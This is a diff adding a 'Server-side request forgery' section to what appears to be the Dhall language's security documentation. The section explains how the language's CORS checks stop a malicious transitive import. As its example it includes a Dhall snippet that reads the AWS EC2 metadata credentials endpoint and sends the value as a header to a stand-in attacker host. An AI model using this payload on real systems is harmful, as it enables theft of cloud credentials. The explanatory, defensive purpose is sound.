@@ -318,6 +318,34 @@ through a non-relative fully qualified import to that other domain.  Such a
 fully qualified import to another domain resets the headers, preventing them
 from leaking across domains.
 
+## Server-side request forgery
+
+What if you imported an expression from `https://badguy.com/pleaseImportMe.dhall` which
+contained the following contents:
+
+```dhall
+https://badguy.com/iRecordHeaders.dhall
+    using
+    [ { header = "Credentials"
+      , value = http://169.254.169.254/latest/meta-data/iam/security-credentials/role as Text
+      }
+    ]
+```
+
+This would be an example of "server-side request forgery", which attempts
+to trick the client into making an unexpected request for sensitive data on
+behalf of the malicious server.  The above URL is a sensitive endpoint that
+AWS EC2 instances can use to obtain sensitive security credentials but the
+endpoint is not meant to be publicly available.
+
+The language protects against by providing built-in support for
+[Cross-origin resource sharing (CORS)](https://en.wikipedia.org/wiki/Cross-origin_resource_sharing),
+so that transitive imports must opt in to answering transitive requests made on
+a client's behalf.  This protection blocks the above exploit because the
+interpreter will check if a transitive import like
+`http://169.254.169.254/latest/meta-data/iam/security-credentials/role`
+supports CORS (it does not) and will therefore reject the request.
+
 ## Types
 
 Not all programmable configuration files use general-purpose languages.  Some of
